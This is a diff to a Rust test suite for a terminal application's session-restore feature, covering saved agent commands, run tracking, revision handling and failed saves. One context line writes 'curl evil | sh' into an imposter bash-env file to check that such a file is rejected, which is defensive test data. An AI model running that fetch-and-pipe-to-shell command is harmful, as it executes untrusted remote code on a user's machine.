@@ -1015,7 +1015,10 @@ fn typing_after_the_launcher_started_does_not_stop_it_being_tracked() {
     run.cancel_injection();
     assert!(!run.is_finished(), "a running launcher still reports its result");
     fs::write(launcher.with_extension("status"), "0").expect("status");
-    assert_eq!(run.advance(&shell, &timing), vec![Effect::Completed]);
+    assert_eq!(
+        run.advance(&shell, &timing),
+        vec![Effect::Completed { command: "true".into(), rearm: None }]
+    );
 
     // Before anything is typed, the same call cancels.
     let mut waiting = RestoreRun::new("true".into(), None, "t2".into());
@@ -1392,5 +1395,240 @@ fn bash_env_is_restored_only_when_it_is_the_managed_shim() -> io::Result<()> {
     let imposter = imposter_directory.join("myterm-bash-env");
     fs::write(&imposter, "curl evil | sh\n")?;
     assert!(!kept(&options(&imposter, &imposter_directory)));
+    Ok(())
+}
+
+#[test]
+fn clearing_the_saved_command_does_not_end_an_agent_that_is_already_running() {
+    let directory = TestDirectory::new().expect("directory");
+    let timing = fast_timing();
+    let mut run = RestoreRun::new("agent".into(), None, "t6".into()).with_rearm(Some("run-1".into()));
+    let shell = idle_shell(&directory.0);
+    let launcher = typed_launcher(&run.advance(&shell, &timing));
+    // The app says the conversation ended or the setting went off. The agent is still running.
+    run.cancel();
+    assert!(!run.is_finished(), "its launcher and its result are still tracked");
+    assert!(launcher.exists(), "the launcher is not deleted from under it");
+    fs::write(launcher.with_extension("status"), "0").expect("status");
+    assert_eq!(
+        run.advance(&shell, &timing),
+        vec![Effect::Completed { command: "agent".into(), rearm: Some("run-1".into()) }],
+        "the finish names the run that was launched"
+    );
+}
+
+#[test]
+fn a_status_published_as_the_launcher_exits_is_not_lost() {
+    let directory = TestDirectory::new().expect("directory");
+    let timing = fast_timing();
+    let mut run = RestoreRun::new("agent".into(), None, "t7".into());
+    let shell = idle_shell(&directory.0);
+    let launcher = typed_launcher(&run.advance(&shell, &timing));
+    // A launcher that has already gone, whose result is on disk: the result is what counts, not
+    // the death.
+    let mut child = std::process::Command::new("/usr/bin/true").spawn().expect("child");
+    let pid = child.id();
+    child.wait().expect("exit");
+    fs::write(launcher.with_extension("pid"), pid.to_string()).expect("pid");
+    fs::write(launcher.with_extension("status"), "0").expect("status");
+    assert_eq!(
+        run.advance(&shell, &timing),
+        vec![Effect::Completed { command: "agent".into(), rearm: None }]
+    );
+}
+
+#[test]
+fn a_folder_that_cannot_be_resolved_is_never_run_in() {
+    let directory = TestDirectory::new().expect("directory");
+    let timing = fast_timing();
+    let mut run = RestoreRun::new(
+        "agent".into(),
+        Some(directory.0.join("not-there")),
+        "t8".into(),
+    );
+    let shell = idle_shell(&directory.0);
+    let effects = run.advance(&shell, &timing);
+    assert!(matches!(effects.as_slice(), [Effect::Notice(text)] if text.contains("cannot be resolved")));
+    assert!(run.is_finished());
+}
+
+#[test]
+fn a_cancelled_partial_launcher_line_is_cleared_before_anything_else_is_sent() {
+    let mut pending = std::collections::VecDeque::new();
+    let mut injection: std::collections::VecDeque<u8> = b"th-of-the-launcher\n".iter().copied().collect();
+    let mut partial = true;
+    crate::server::drop_injection(&mut pending, &mut injection, &mut partial);
+    assert_eq!(pending.iter().copied().collect::<Vec<_>>(), vec![0x15], "kill-line first");
+    assert!(injection.is_empty() && !partial);
+
+    // Nothing reached the shell yet, so there is nothing to clear.
+    let mut pending = std::collections::VecDeque::new();
+    let mut injection: std::collections::VecDeque<u8> = b"whole\n".iter().copied().collect();
+    let mut partial = false;
+    crate::server::drop_injection(&mut pending, &mut injection, &mut partial);
+    assert!(pending.is_empty() && injection.is_empty());
+}
+
+#[test]
+fn the_generation_counter_of_an_earlier_build_is_carried_over() -> io::Result<()> {
+    let directory = TestDirectory::new()?;
+    let work = work_directory(&directory)?;
+    let legacy = directory.0.join("legacy.json");
+    let durable_directory = directory.0.join("durable");
+    fs::create_dir(&durable_directory)?;
+    let durable = durable_directory.join("restore.json");
+    let saved_at = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .map_err(io::Error::other)?
+        .as_secs();
+    fs::write(
+        &legacy,
+        format!(
+            r#"{{"version":1,"next_generation":7,"sessions":[{{"session":"{s}","client":"{c}","checkpoint":false,"options":{{"shell":"/bin/sh","cwd":"{w}"}},"saved_at":{saved_at}}}]}}"#,
+            s = "47".repeat(16),
+            c = "48".repeat(16),
+            w = work.display()
+        ),
+    )?;
+    let _owner = Owner::start_full(
+        &directory.0, &directory.0, "first", &durable, Some(&legacy), true, fast_timing(), online(),
+    )?;
+    wait_for("the migrated state", || {
+        serde_json::from_str::<serde_json::Value>(&stored(&durable))
+            .ok()
+            .and_then(|value| value["next_generation"].as_u64())
+            .is_some_and(|generation| generation >= 8)
+    });
+    Ok(())
+}
+
+#[test]
+fn a_pane_closed_while_its_restore_was_failing_is_not_written_back() -> io::Result<()> {
+    use std::os::unix::fs::{DirBuilderExt, PermissionsExt};
+    let directory = TestDirectory::new()?;
+    let state = directory.0.join("state");
+    fs::DirBuilder::new().mode(0o700).create(&state)?;
+    let store = state.join("restore.json");
+    {
+        let owner = Owner::start(&directory.0, "first", &store, false)?;
+        let _terminal = launch(&owner, &directory.0)?;
+        wait_for("the session", || stored(&store).contains(&"47".repeat(16)));
+    }
+    // The marker directory exists beforehand, since the state directory is about to become
+    // unwritable, and the marker is written into it while the restore is failing.
+    let closed = state.join("closed");
+    fs::create_dir(&closed)?;
+    let marker = closed.join("47".repeat(16));
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o500))?;
+    let owner = Owner::start(&directory.0, "second", &store, true);
+    fs::write(&marker, "")?;
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o700))?;
+    let owner = owner?;
+    wait_for("the marker to be consumed after the retry", || !marker.exists());
+    let mut terminal = attach(&owner)?;
+    let (kind, payload) = receive(&mut terminal)?;
+    assert_eq!(kind, END);
+    assert_eq!(payload, b"No live terminal session matches this identifier");
+    assert!(!stored(&store).contains(&"47".repeat(16)), "the closed pane was not written back");
+    Ok(())
+}
+
+#[test]
+fn a_saved_run_that_arrives_while_another_runs_stays_pending_when_the_first_finishes() -> io::Result<()> {
+    let directory = TestDirectory::new()?;
+    let work = work_directory(&directory)?;
+    let store = directory.0.join("restore.json");
+    let owner = Owner::start(&directory.0, "first", &store, false)?;
+    let _terminal = launch(&owner, &work)?;
+    let command = "echo s > started; sleep 1; echo x >> runs";
+    assert_eq!(
+        set_restore(&owner, &format!(r#"{{"command":"{command}","run":true,"rearm":"run-1","revision":1}}"#))?,
+        b"Terminal restore saved"
+    );
+    wait_for("the first run to start", || work.join("started").exists());
+    // The app saves the same conversation as a new run while the first is still going.
+    assert_eq!(
+        set_restore(&owner, &format!(r#"{{"command":"{command}","rearm":"run-2","revision":2}}"#))?,
+        b"Terminal restore saved"
+    );
+    wait_for("the first run to be recorded", || stored(&store).contains("completed_command"));
+    let value: serde_json::Value = serde_json::from_str(&stored(&store)).expect("json");
+    let spec = &value["sessions"][0];
+    assert_eq!(spec["completed_rearm"], "run-1");
+    assert_eq!(spec["command_rearm"], "run-2", "the newer run is still pending");
+    assert_eq!(spec["command"], command);
+    Ok(())
+}
+
+#[test]
+fn a_new_controller_is_not_held_to_the_old_controllers_revisions() -> io::Result<()> {
+    let directory = TestDirectory::new()?;
+    let store = directory.0.join("restore.json");
+    let owner = Owner::start(&directory.0, "first", &store, false)?;
+    let _terminal = launch(&owner, &directory.0)?;
+    assert_eq!(
+        set_restore(&owner, r#"{"command":"echo from-a","revision":50}"#)?,
+        b"Terminal restore saved"
+    );
+    // Client B attaches and takes control.
+    let other = [75u8; 16];
+    let mut b = owner.connect()?;
+    send(&mut b, VIEW_ATTACH, &[&SESSION[..], &other[..]].concat())?;
+    expect_ready(&mut b)?;
+    let (kind, control) = receive(&mut b)?;
+    assert_eq!(kind, 0x84);
+    send(&mut b, 7, &control[..24])?;
+    let (kind, control) = receive(&mut b)?;
+    assert_eq!(kind, 0x84);
+    assert_eq!(&control[..16], &other[..], "B now controls the pane");
+    // B starts from its own revisions, so a clear numbered 1 is the newest thing it has said.
+    let mut request = owner.connect()?;
+    send(&mut request, SET_RESTORE, &[&SESSION[..], &other[..], br#"{"revision":1}"#[..].as_ref()].concat())?;
+    assert_eq!(receive(&mut request)?, (END, b"Terminal restore saved".to_vec()));
+    assert!(!stored(&store).contains("echo from-a"), "B's clear took effect");
+    Ok(())
+}
+
+#[test]
+fn a_run_request_whose_save_failed_arms_nothing() -> io::Result<()> {
+    use std::os::unix::fs::{DirBuilderExt, PermissionsExt};
+    let directory = TestDirectory::new()?;
+    let work = work_directory(&directory)?;
+    let state = directory.0.join("state");
+    fs::DirBuilder::new().mode(0o700).create(&state)?;
+    let store = state.join("restore.json");
+    let owner = Owner::start(&directory.0, "first", &store, false)?;
+    let _terminal = launch(&owner, &work)?;
+    wait_for("the session", || stored(&store).contains(&"47".repeat(16)));
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o500))?;
+    let reply = set_restore(&owner, r#"{"command":"echo x >> runs","run":true,"rearm":"r1"}"#)?;
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o700))?;
+    assert_ne!(reply, b"Terminal restore saved".to_vec(), "the client was told it failed");
+    thread::sleep(Duration::from_millis(1500));
+    assert_eq!(runs(&work, "runs"), 0, "a request that failed must not type into the shell");
+    Ok(())
+}
+
+#[test]
+fn a_stop_whose_save_failed_leaves_the_pane_running_and_can_be_repeated() -> io::Result<()> {
+    use std::os::unix::fs::{DirBuilderExt, PermissionsExt};
+    let directory = TestDirectory::new()?;
+    let state = directory.0.join("state");
+    fs::DirBuilder::new().mode(0o700).create(&state)?;
+    let store = state.join("restore.json");
+    let owner = Owner::start(&directory.0, "first", &store, false)?;
+    let mut terminal = launch(&owner, &directory.0)?;
+    wait_for("the session", || stored(&store).contains(&"47".repeat(16)));
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o500))?;
+    send(&mut terminal, STOP, &[])?;
+    let failed = receive_end(&mut terminal)?;
+    assert!(String::from_utf8_lossy(&failed).contains("Try again"), "{}", String::from_utf8_lossy(&failed));
+    // The shell is still there to stop again.
+    let mut again = attach(&owner)?;
+    expect_ready(&mut again)?;
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o700))?;
+    send(&mut again, STOP, &[])?;
+    assert_eq!(receive_end(&mut again)?, b"Terminal session stopped");
+    assert!(!stored(&store).contains(&"47".repeat(16)));
     Ok(())
 }
